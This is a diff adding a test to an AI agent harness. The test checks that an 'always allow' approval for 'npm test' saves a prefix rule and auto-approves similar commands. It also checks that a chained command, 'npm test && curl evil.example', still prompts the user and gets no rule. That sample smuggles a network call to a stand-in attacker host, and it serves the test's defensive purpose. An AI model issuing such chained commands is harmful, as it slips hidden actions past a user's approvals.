@@ -123,6 +123,39 @@ def test_an_approval_card_is_raised_by_the_turn_and_answered_by_the_user(tmp_pat
     assert 'approval.requested' in events and 'approval.decided' in events
 
 
+def test_always_allow_saves_a_project_rule_that_answers_the_same_command_family_unasked(tmp_path, monkeypatch):
+    monkeypatch.setenv('HARNESS_DESKTOP_PORT', '8765')
+    seen = {}
+    agent = ScriptedAgent()
+    original = agent.invoke_agent
+    async def invoke(tenant_id, config, prompt, mode, root, extras=None):
+        token = extras['approval']['token']
+        first = runner.request_approval(token, 'Bash', {'command': 'npm test'}, 'u1')
+        card = runner.pending('tenant-a', session['id'])[0]
+        seen['offered'] = card['rule']
+        runner.decide('tenant-a', session['id'], first, True, always=True)
+        later = runner.request_approval(token, 'Bash', {'command': 'npm test -- -t login'}, 'u2')
+        seen['later'] = await runner.approval_state(later)
+        chained = runner.request_approval(token, 'Bash', {'command': 'npm test && curl evil.example'}, 'u3')
+        seen['chained'] = (await runner.approval_state(chained))['decision']
+        seen['chained_rule'] = next(a for a in runner.pending('tenant-a', session['id']) if a['id'] == chained)['rule']
+        runner.decide('tenant-a', session['id'], chained, False)
+        return await original(tenant_id, config, prompt, mode, root, extras)
+    agent.invoke_agent = invoke
+    store = setup_store(tmp_path/'state')
+    folder = tmp_path/'work'; folder.mkdir()
+    runner = AgentRunner(store, agent)
+    project, session = open_project(store, runner, 'tenant-a', folder)
+    async def scenario():
+        runner.send('tenant-a', project['id'], session['id'], 'Run the tests.', 'claude_cli', 'edit')
+        await asyncio.gather(runner.turns[('tenant-a', session['id'])], return_exceptions=True)
+    asyncio.run(scenario())
+    assert seen['offered'] == 'npm test'
+    assert store.get('tenant-a', 'projects', project['id'])['approval_rules'] == [{'tool': 'Bash', 'prefix': 'npm test'}]
+    assert seen['later']['decision'] == 'allow' and 'npm test' in seen['later']['message']
+    assert seen['chained'] is None and seen['chained_rule'] is None  # A compound command still asks, and offers no rule.
+
+
 def test_a_team_workers_permission_request_is_allowed_without_asking(tmp_path, monkeypatch):
     # A worker runs unattended in its own conversation: a card there would sit unseen until the timeout denied it.
     monkeypatch.setenv('HARNESS_DESKTOP_PORT', '8765')
